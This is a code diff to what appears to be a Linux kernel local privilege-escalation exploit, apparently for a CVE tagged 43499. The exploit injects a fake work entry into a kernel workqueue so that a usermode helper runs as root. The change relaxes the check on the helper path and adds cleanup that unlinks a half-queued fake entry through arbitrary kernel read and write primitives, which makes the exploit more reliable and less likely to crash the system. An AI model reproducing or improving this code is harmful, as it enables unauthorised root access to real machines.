@@ -2652,6 +2652,7 @@ static int install_workqueue_umh_root(int fd) {
   
   int list_prev_changed = 0;
   int published = 0;
+  int unpublished = 0;
   uint32_t complete_done = 0;
   int socket_ok = 0;
   int result = 0;
@@ -2660,11 +2661,9 @@ static int install_workqueue_umh_root(int fd) {
   const char *root_umh_path = ROOT_UMH_PATH;
 #if defined(APP_PAYLOAD) && APP_PAYLOAD
   const char *app_root_umh_path = getenv("CVE43499_ROOT_HELPER");
-  if (!app_root_umh_path || app_root_umh_path[0] != '/') {
-    pr_error("root umh missing CVE43499_ROOT_HELPER\n");
-    return 0;
+  if (app_root_umh_path && app_root_umh_path[0] == '/') {
+    root_umh_path = app_root_umh_path;
   }
-  root_umh_path = app_root_umh_path;
 #endif
   rmg_diag("ROOT umh start helper=%s work=%016zx data=%016zx\n", root_umh_path,
            (uintptr_t)fake_work_addr, (uintptr_t)umh_data_addr);
@@ -3195,10 +3194,29 @@ cleanup:
       pr_error("root umh prepublish rollback failed\n");
     }
   } else if (!complete_done) {
-    pr_error("root umh published but incomplete; scratch retained\n");
+    /* The entry is live in the pool worklist. Unlink it under a readback
+     * check so no kernel list keeps a next pointer into memory that only
+     * this process owns; if the entry already moved, the check fails and
+     * we leave it alone. */
+    uint64_t still_queued = 0;
+    if (root_read64(fd, worklist, &still_queued) &&
+        still_queued == fake_entry &&
+        root_restore64(fd, worklist, fake_entry, list_next)) {
+      unpublished = 1;
+      if (list_prev_changed) {
+        root_restore64(fd, worklist + sizeof(uint64_t), fake_entry,
+                       list_prev);
+      }
+      pr_warning("root umh published but incomplete; entry unlinked "
+                 "next=%016llx\n", (unsigned long long)list_next);
+    } else {
+      pr_error("root umh published but incomplete; entry still queued "
+               "next=%016llx scratch retained\n",
+               (unsigned long long)still_queued);
+    }
   }
 
-  if (scratch_saved && (!published || complete_done)) {
+  if (scratch_saved && (!published || complete_done || unpublished)) {
     int work_restore = root_write_data(
         fd, fake_work_addr, saved_work, sizeof(saved_work));
     int data_restore = root_write_data(
